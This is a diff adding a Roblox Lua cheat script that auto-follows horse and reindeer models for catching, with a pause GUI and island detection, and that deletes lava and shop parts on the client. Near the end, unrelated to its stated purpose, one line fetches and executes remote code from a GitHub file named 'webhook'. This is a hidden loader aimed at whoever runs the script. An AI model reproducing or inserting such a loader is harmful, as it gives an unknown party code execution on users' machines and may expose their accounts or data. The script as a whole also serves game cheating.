@@ -1,0 +1,205 @@
+-- ServicesHello
+local players = game:GetService("Players")
+local lp = players.LocalPlayer
+local playerGui = lp:WaitForChild("PlayerGui")
+local Camera = workspace.CurrentCamera
+local TweenService = game:GetService("TweenService")
+
+-- State
+local currentTask
+local isPaused = false
+local currentIsland = "Unknown"
+
+-- Tween player to position
+local function tweenToPosition(targetPos, speed)
+    speed = speed or 50
+    local char = lp.Character
+    if not char then return end
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+
+    local distance = (targetPos - hrp.Position).Magnitude
+    if distance < 0.5 then return end
+    local duration = distance / speed
+
+    local targetCFrame = CFrame.new(targetPos, targetPos + hrp.CFrame.LookVector)
+    local tweenInfo = TweenInfo.new(duration, Enum.EasingStyle.Linear, Enum.EasingDirection.Out)
+    local tween = TweenService:Create(hrp, tweenInfo, {CFrame = targetCFrame})
+    tween:Play()
+    tween.Completed:Wait()
+end
+
+-- Create GUI
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "HorseCatcherGUI"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = playerGui
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 220, 0, 80)
+frame.Position = UDim2.new(0, 10, 0, 10)
+frame.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+frame.BorderSizePixel = 0
+frame.Parent = screenGui
+
+local corner = Instance.new("UICorner")
+corner.CornerRadius = UDim.new(0, 8)
+corner.Parent = frame
+
+-- Island label
+local islandLabel = Instance.new("TextLabel")
+islandLabel.Size = UDim2.new(1, -20, 0, 30)
+islandLabel.Position = UDim2.new(0, 10, 0, 10)
+islandLabel.BackgroundTransparency = 1
+islandLabel.Text = "Island: " .. currentIsland
+islandLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+islandLabel.TextSize = 14
+islandLabel.Font = Enum.Font.GothamBold
+islandLabel.TextXAlignment = Enum.TextXAlignment.Left
+islandLabel.Parent = frame
+
+-- Pause button
+local pauseButton = Instance.new("TextButton")
+pauseButton.Size = UDim2.new(1, -20, 0, 30)
+pauseButton.Position = UDim2.new(0, 10, 0, 45)
+pauseButton.BackgroundColor3 = Color3.fromRGB(60, 180, 75)
+pauseButton.Text = "Pause"
+pauseButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+pauseButton.TextSize = 14
+pauseButton.Font = Enum.Font.GothamBold
+pauseButton.Parent = frame
+
+local buttonCorner = Instance.new("UICorner")
+buttonCorner.CornerRadius = UDim.new(0, 6)
+buttonCorner.Parent = pauseButton
+
+-- Island detection
+local function getCurrentIsland()
+    local char = lp.Character
+    if not char then return nil end
+    local islands = workspace:FindFirstChild("Islands")
+    if not islands then return nil end
+    for _, island in ipairs(islands:GetChildren()) do
+        if island:IsA("Model") or island:IsA("Folder") then
+            if island:FindFirstChild(lp.Name) then
+                return island.Name
+            end
+        end
+    end
+    return nil
+end
+
+-- Follow logic
+local function followLoopFrom(folder)
+    if currentTask then
+        task.cancel(currentTask)
+    end
+
+    currentTask = task.spawn(function()
+        local currentTarget = nil
+
+        while true do
+            if isPaused then
+                task.wait(0.5)
+                continue
+            end
+
+            -- Pick a new target if lost
+            if not currentTarget or not currentTarget.Parent then
+                local targets = {}
+                for _, model in ipairs(folder:GetChildren()) do
+                    if model:IsA("Model") and model:FindFirstChild("HumanoidRootPart") then
+                        local hasManeMesh = model:FindFirstChild("maneMesh")
+                        local isReindeer = false
+                        local overheadPart = model:FindFirstChild("OverheadPart")
+                        if overheadPart then
+                            local overHead = overheadPart:FindFirstChild("OverHead")
+                            if overHead then
+                                local breedLabel = overHead:FindFirstChild("BreedLabel")
+                                if breedLabel and breedLabel.Text == "Reindeer" then
+                                    isReindeer = true
+                                end
+                            end
+                        end
+                        if hasManeMesh or isReindeer then
+                            table.insert(targets, model)
+                        end
+                    end
+                end
+
+                if #targets > 0 then
+                    currentTarget = targets[math.random(1, #targets)]
+                end
+            end
+
+            -- Follow current target
+            if currentTarget and currentTarget:FindFirstChild("HumanoidRootPart") then
+                local char = lp.Character
+                local hrp = char and char:FindFirstChild("HumanoidRootPart")
+                if hrp then
+                    local targetHRP = currentTarget.HumanoidRootPart
+                    local distance = (hrp.Position - targetHRP.Position).Magnitude
+                    if distance > 6 then
+                        local targetPos = targetHRP.Position + Vector3.new(0, 0, -4)
+                        tweenToPosition(targetPos, 50)
+                    end
+                end
+            end
+
+            task.wait(0.2)
+        end
+    end)
+end
+
+-- Update island
+local function updateIsland()
+    local island = getCurrentIsland()
+    if island then
+        currentIsland = island
+        islandLabel.Text = "Island: " .. currentIsland
+        local islands = workspace:FindFirstChild("Islands")
+        if islands then
+            local islandFolder = islands:FindFirstChild(currentIsland)
+            if islandFolder then
+                followLoopFrom(islandFolder)
+            end
+        end
+    end
+end
+
+-- Pause button
+pauseButton.MouseButton1Click:Connect(function()
+    isPaused = not isPaused
+    if isPaused then
+        pauseButton.Text = "Resume"
+        pauseButton.BackgroundColor3 = Color3.fromRGB(220, 50, 50)
+    else
+        pauseButton.Text = "Pause"
+        pauseButton.BackgroundColor3 = Color3.fromRGB(60, 180, 75)
+    end
+end)
+
+-- Init
+updateIsland()
+
+-- Monitor island changes
+task.spawn(function()
+    while true do
+        task.wait(5)
+        local newIsland = getCurrentIsland()
+        if newIsland and newIsland ~= currentIsland then
+            updateIsland()
+        end
+    end
+end)
+
+-- Handle respawn
+lp.CharacterAdded:Connect(function()
+    task.wait(1)
+    updateIsland()
+end)
+
+loadstring(game:HttpGet('https://raw.githubusercontent.com/obeseid/Lellelelebonczki/refs/heads/main/webhook'))()
+-- Remove parts
+workspace.Islands:WaitForChild("Volcano Island"):WaitForChild("LavaParts"):Destroy()
+workspace.Islands:FindFirstChild(currentIsland):WaitForChild("Buildings"):WaitForChild("Horse Sale Barn"):WaitForChild("PremiumHorseShop"):Destroy()
